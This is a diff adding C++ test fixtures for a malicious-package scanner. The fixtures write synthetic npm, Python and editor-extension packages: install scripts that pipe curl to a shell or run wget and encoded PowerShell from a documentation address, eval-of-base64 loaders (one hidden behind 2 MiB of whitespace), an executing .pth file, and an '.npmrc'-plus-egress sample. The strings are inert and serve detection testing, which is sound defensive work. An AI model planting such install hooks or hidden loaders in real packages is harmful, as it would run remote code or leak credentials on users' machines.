@@ -3,6 +3,7 @@
 #include "app/cleanup_controller.hpp"
 #include "app/dependency_controller.hpp"
 #include "app/leftover_controller.hpp"
+#include "app/package_controller.hpp"
 #include "platform/dir_listing.hpp"
 #include "platform/storage_walk.hpp"
 #include "platform/collectors.hpp"
@@ -1523,6 +1524,176 @@ int main(int argc, char** argv) {
         std::atomic_bool stop{true};
         check(zeroday::runLeftoverScan(env, stop).cancelled, "Cancelled leftover scan says so");
         QDir(base).removeRecursively();
+    }
+    // Package scanner (PLAN.md §10, M18): inert synthetic packages only. Strings look like the patterns the
+    // rules check for and decode, at most, to a harmless marker; nothing is run, required or fetched.
+    {
+        const auto tree = root + "/pkgscan";
+        const QByteArray marker = "WkVST0RBWS1JTkVSVC1NQVJLRVI=";  // base64 of an inert marker string
+        QByteArray benign;
+        for (int i = 0; i < 300; ++i) benign += "var a" + QByteArray::number(i) + "=function(b){return b+" + QByteArray::number(i) + "};";
+        QByteArray obfuscated;
+        for (int i = 0; i < 40; ++i) obfuscated += "var _0x1a2b = " + QByteArray::number(i) + ";";
+        // A project with a flagged install target; its own source is not read.
+        write(tree + "/proj/package.json", R"({"name":"demo-app","version":"1.0.0","scripts":{"postinstall":"node scripts/post.js"}})");
+        write(tree + "/proj/scripts/post.js", "const u = 'https://example.invalid/a.exe'; fs.writeFile('a.exe', data);");
+        write(tree + "/proj/src/other.js", "eval(atob('" + marker + "'));");
+        const auto nm = tree + "/proj/node_modules";
+        write(nm + "/benign-lib/package.json", R"({"name":"benign-lib","version":"2.0.0"})");
+        write(nm + "/benign-lib/index.js", benign);
+        write(nm + "/installer-pkg/package.json", R"({"name":"installer-pkg","version":"1.0.0","scripts":{"postinstall":"curl -s http://192.0.2.1/x | sh"}})");
+        write(nm + "/decoder-pkg/package.json", R"({"name":"decoder-pkg","version":"1.0.0"})");
+        write(nm + "/decoder-pkg/index.js", "module.exports = eval(atob('" + marker + "'));");
+        write(nm + "/zeroday-synthetic-evil-pkg/package.json", R"({"name":"zeroday-synthetic-evil-pkg","version":"1.0.0"})");
+        write(nm + "/lodahs/package.json", R"({"name":"lodahs","version":"1.0.0"})");
+        write(nm + "/lodahs/index.js", benign);
+        write(nm + "/obf-pkg/package.json", R"({"name":"obf-pkg","version":"1.0.0"})");
+        write(nm + "/obf-pkg/index.js", obfuscated);
+        write(nm + "/@scope/steal/package.json", R"({"name":"@scope/steal","version":"0.1.0"})");
+        write(nm + "/@scope/steal/index.js", "const p = '.npmrc'; https.request('https://example.invalid/x');");
+        write(nm + "/big-pkg/package.json", R"({"name":"big-pkg","version":"1.0.0"})");
+        write(nm + "/big-pkg/big.js", QByteArray(2 * 1024 * 1024, ' ') + "eval(atob('" + marker + "'));");
+        write(nm + "/outer/package.json", R"({"name":"outer","version":"1.0.0"})");
+        write(nm + "/outer/node_modules/inner-evil/package.json", R"({"name":"inner-evil","version":"1.0.0","scripts":{"install":"wget http://192.0.2.1/y"}})");
+        write(nm + "/outer/node_modules/zeroday-synthetic-evil-pkg/package.json", R"({"name":"zeroday-synthetic-evil-pkg","version":"1.0.1"})");
+        write(nm + "/.pnpm/pnpm-evil@1.0.0_abc/node_modules/pnpm-evil/package.json", R"({"name":"pnpm-evil","version":"1.0.0","scripts":{"postinstall":"powershell -enc AAAA"}})");
+        write(nm + "/.bin/tool.js", "eval(atob('" + marker + "'));");  // .bin is not a package
+        // Python: a .pth that executes, a clean package, and an installed distribution on the offline list.
+        const auto site = tree + "/venv/Lib/site-packages";
+        write(site + "/evilpth.pth", "import os\nimport base64; exec(base64.b64decode('QUJD'))\n");
+        write(site + "/goodpkg/__init__.py", "def add(a, b):\n    return a + b\n");
+        write(site + "/zeroday_synthetic_evil_py-0.0.1.dist-info/METADATA", "Name: zeroday-synthetic-evil-py\nVersion: 0.0.1\n");
+        // Editor extensions.
+        const auto ext = tree + "/home/.vscode/extensions";
+        write(ext + "/zeroday.synthetic-evil-ext-1.0.0/package.json", R"({"name":"synthetic-evil-ext","version":"1.0.0"})");
+        write(ext + "/pub.ok-ext-1.2.3/extension.js", benign);
+        QByteArray installerBytes;
+        { QFile f(nm + "/installer-pkg/package.json"); check(f.open(QIODevice::ReadOnly), "Package fixture readable"); installerBytes = f.readAll(); }
+        const auto installerHash = hash(installerBytes);
+
+        const auto iocs = zeroday::loadPackageIocs();
+        check(iocs.error.empty() && iocs.entries.size() == 4 && iocs.synthetic && !iocs.as_of.empty() && !iocs.license.empty(), "Bundled IOC list loads, is labelled synthetic and carries provenance");
+        const std::atomic_bool go{false};
+        zeroday::PackageScanOptions options;
+        options.roots = {tree};
+        options.iocs = iocs;
+        auto scan = zeroday::runPackageScan(options, go);
+        const auto find = [&](const QString& name) -> const zeroday::PackageInfo* {
+            for (const auto& p : scan.packages) if (p.name == name) return &p;
+            return nullptr;
+        };
+        check(!scan.cancelled && scan.npmPackages == 12 && scan.pythonPackages == 2 && scan.editorExtensions == 2 && scan.projectsChecked >= 1, "Package counts: npm 12, python 2, editors 2");
+        check(scan.iocEntries == 4 && scan.iocSynthetic, "Result carries the IOC list provenance");
+        const auto* installer = find("installer-pkg");
+        check(installer && installer->severity == zeroday::pkg::Severity::medium && installer->verdict == zeroday::pkg::Verdict::needs_review &&
+              installer->rule == "package.install_script.exec" && installer->installScripts.size() == 1, "Install script that pipes curl to a shell: medium needs_review");
+        check(installer && installer->files.size() == 1 && installer->files[0].sha256 == installerHash && installer->files[0].relative == "package.json", "Finding file hash is the SHA-256 of the analysed bytes");
+        const auto* decoder = find("decoder-pkg");
+        check(decoder && decoder->rule == "package.decode_exec" && decoder->files.size() == 1 && decoder->files[0].relative == "index.js", "eval of decoded text is a decode_exec signal on that file");
+        const auto* steal = find("@scope/steal");
+        check(steal && steal->rule == "package.sensitive_access_egress" && steal->severity == zeroday::pkg::Severity::medium, "Scoped package with credential path and egress");
+        const auto* inner = find("inner-evil");
+        const auto* pnpm = find("pnpm-evil");
+        check(inner && pnpm && inner->rule == "package.install_script.exec" && pnpm->rule == "package.install_script.exec", "Nested node_modules and the pnpm store are scanned");
+        const auto* project = find("demo-app");
+        check(project && project->project && project->rule == "package.native_drop" && project->signalList.size() == 1 && project->files.size() == 1 && project->files[0].relative == "scripts/post.js",
+              "Project: only its install target is read, never its source");
+        int high = 0, ioc = 0;
+        for (const auto& p : scan.packages) { high += p.severity == zeroday::pkg::Severity::high; ioc += p.iocMatch; }
+        check(high == 3 && ioc == 3, "Exactly the three IOC matches (npm, Python, editor) are high");
+        const auto* evil = find("zeroday-synthetic-evil-pkg");
+        check(evil && evil->version == "1.0.0" && evil->verdict == zeroday::pkg::Verdict::known_malicious && evil->files.size() == 1, "Exact name and version match is known_malicious");
+        check(std::count_if(scan.packages.begin(), scan.packages.end(), [](const zeroday::PackageInfo& p) { return p.name == "zeroday-synthetic-evil-pkg"; }) == 1, "The same name at another version is not a match");
+        const auto* dist = find("zeroday-synthetic-evil-py");
+        check(dist && dist->iocMatch && dist->ecosystem == zeroday::pkg::Ecosystem::python && dist->files.size() == 1, "Installed Python distribution on the list");
+        const auto* editor = find("zeroday.synthetic-evil-ext");
+        check(editor && editor->iocMatch && editor->ecosystem == zeroday::pkg::Ecosystem::editor_extension, "Editor extension on the list");
+        const auto* pth = find("evilpth");
+        check(pth && pth->rule == "package.python.pth_exec" && pth->severity == zeroday::pkg::Severity::medium, "Python .pth that executes decoded text");
+        const auto* typo = find("lodahs");
+        check(typo && typo->severity == zeroday::pkg::Severity::low && typo->rule == "package.typosquat" && typo->files.isEmpty(), "Typosquat-like name is a weak, file-less signal");
+        const auto* obf = find("obf-pkg");
+        check(obf && obf->severity == zeroday::pkg::Severity::low && obf->verdict == zeroday::pkg::Verdict::needs_review && obf->files.isEmpty(), "Obfuscation alone is low and creates no finding file");
+        check(!find("benign-lib") && !find("goodpkg") && !find("pub.ok-ext") && !find("big-pkg") && !find("tool"), "Benign minified bundles, clean packages, .bin and oversized files are not flagged");
+        check(scan.skippedOversized >= 1 && scan.partialPackages >= 1, "An oversized file is a coverage gap, not clean");
+        check(scan.installScriptPackages >= 3, "Install scripts are counted");
+        check(QFileInfo(nm + "/decoder-pkg/index.js").size() > 0 && QFileInfo(nm + "/big-pkg/big.js").size() > 2 * 1024 * 1024, "The scan changed no files");
+        std::atomic_bool stop{true};
+        check(zeroday::runPackageScan(options, stop).cancelled, "A cancelled package scan says so");
+        options.python = false; options.editors = false;
+        const auto npmOnly = zeroday::runPackageScan(options, go);
+        check(npmOnly.pythonPackages == 0 && npmOnly.editorExtensions == 0 && npmOnly.npmPackages == 12, "Ecosystem switches are honoured");
+
+        // Controller: saves findings through the existing tables, filters, counts-only notice.
+        const auto pkgDb = root + "/database/packages.sqlite";
+        check(zeroday::initialize_database(pkgDb).ready, "Package findings database");
+        zeroday::PackageController controller(pkgDb);
+        bool finished = false, complete = true;
+        QString notice;
+        QVariantList rows;
+        QObject::connect(&controller, &zeroday::PackageController::finished, [&](bool ok, const QString& text) { finished = true; complete = ok; notice = text; });
+        QObject::connect(&controller, &zeroday::PackageController::findingsReady, [&](const QVariantList& list) { rows = list; });
+        check(!controller.start({tree + "/does-not-exist"}), "Package scan refuses a missing folder");
+        check(controller.start({tree}) && !controller.start({tree}), "Package scan starts once");
+        QElapsedTimer waitClock; waitClock.start();
+        while ((!finished || rows.isEmpty()) && waitClock.elapsed() < 60000) { QCoreApplication::processEvents(); QThread::msleep(1); }
+        controller.waitForIdle();
+        QCoreApplication::processEvents();
+        auto& model = controller.model();
+        check(finished && controller.hasResult() && model.totalCount() == 12 && !complete, "Controller lists 12 flagged packages and reports the gap");
+        check(!notice.contains(tree) && !notice.contains("installer-pkg") && !notice.contains(QDir::toNativeSeparators(tree)), "Finished notice has counts, not paths or names");
+        check(rows.size() == 10, "Ten file findings (medium and above) were saved and announced");
+        QString firstId;
+        for (const auto& item : rows) {
+            const auto row = item.toMap();
+            if (firstId.isEmpty()) firstId = row.value("id").toString();
+            check(row.value("artifactKind") == "local_file" && row.value("sha256").toString().size() == 64 && !row.value("explanation").toString().isEmpty() &&
+                  (row.value("verdict") == "known_malicious") == (row.value("rule") == "package.ioc.known_malicious"), "Finding rows carry evidence, hash and rule");
+        }
+        {
+            Db db(pkgDb);
+            check(db.scalar("SELECT count(*) FROM findings").toInt() == 10 && db.scalar("SELECT count(*) FROM findings WHERE verdict='known_malicious'").toInt() == 3, "Findings saved: 10, three on the offline list");
+            check(db.scalar("SELECT count(*) FROM findings WHERE indicator_tier='package-heuristic' AND evidence_grade='file-pattern' AND verdict='needs_review'").toInt() == 7, "Heuristic findings are file-pattern needs_review");
+            check(db.scalar("SELECT count(*) FROM findings WHERE indicator LIKE 'lodahs%' OR indicator LIKE 'obf-pkg%'").toInt() == 0, "Weak-only packages create no finding");
+            check(db.scalar("SELECT sha256 FROM file_observations WHERE observed_path LIKE '%installer-pkg%'").toString() == installerHash, "Observation stores the analysed hash");
+            check(db.scalar("SELECT state FROM coverage WHERE check_id='package-scanner'").toString() == "partial", "Coverage row records the gap");
+            check(db.scalar("SELECT state FROM scans WHERE configuration_json LIKE '%package_scanner_v1%'").toString() == "partial", "Scan row is partial, not completed");
+        }
+#ifdef Q_OS_WIN
+        zeroday::ResponseController response(true, pkgDb);
+        check(response.selectAction(firstId, "quarantine") && response.selection().value("sha256").toString().size() == 64, "A package finding is an eligible per-file quarantine request (nothing is quarantined here)");
+#endif
+        model.setFilter("python", "", "", false);
+        check(model.shownCount() == 2, "Python filter");
+        model.setFilter("", "ioc", "", false);
+        check(model.shownCount() == 3, "Offline-list filter");
+        model.setFilter("", "low", "", false);
+        check(model.shownCount() == 2, "Weak-signals filter");
+        model.setFilter("", "", "", true);
+        check(model.shownCount() == 4, "Install-script filter (curl, wget, powershell, project)");
+        model.setFilter("", "", "steal", false);
+        check(model.shownCount() == 1, "Text filter");
+        model.setFilter("", "", "", false);
+        check(model.data(model.index(0), zeroday::PackageModel::SeverityRole).toString() == "high", "Worst first");
+        {
+            // Benchmark: 60 benign packages, 30 source files of about 4 KiB each.
+            const auto bench = root + "/pkgbench/node_modules";
+            QByteArray source;
+            while (source.size() < 4096) source += "var value" + QByteArray::number(source.size()) + "=function(a){return a*2};\n";
+            for (int p = 0; p < 60; ++p) {
+                write(bench + "/bench-" + QString::number(p) + "/package.json", "{\"name\":\"bench-" + QByteArray::number(p) + "\",\"version\":\"1.0.0\"}");
+                for (int f = 0; f < 30; ++f) write(bench + "/bench-" + QString::number(p) + "/lib/f" + QString::number(f) + ".js", source);
+            }
+            zeroday::PackageScanOptions benchOptions;
+            benchOptions.roots = {root + "/pkgbench"};
+            benchOptions.iocs = iocs;
+            QElapsedTimer clock; clock.start();
+            const auto benchResult = zeroday::runPackageScan(benchOptions, go);
+            std::cout << "BENCH package scan of 60 packages (" << benchResult.filesScanned << " files, " << benchResult.bytesRead / 1024 << " KiB read): " << clock.elapsed() << " ms\n";
+            check(benchResult.npmPackages == 60 && benchResult.filesScanned == 60 * 31 && benchResult.packages.isEmpty(), "Package benchmark fully read, nothing flagged");
+            QDir(root + "/pkgbench").removeRecursively();
+        }
+        QDir(tree).removeRecursively();
     }
     std::cout << checks << " backend fixture assertions; " << failures << " failures.\n";
     return failures ? 1 : 0;
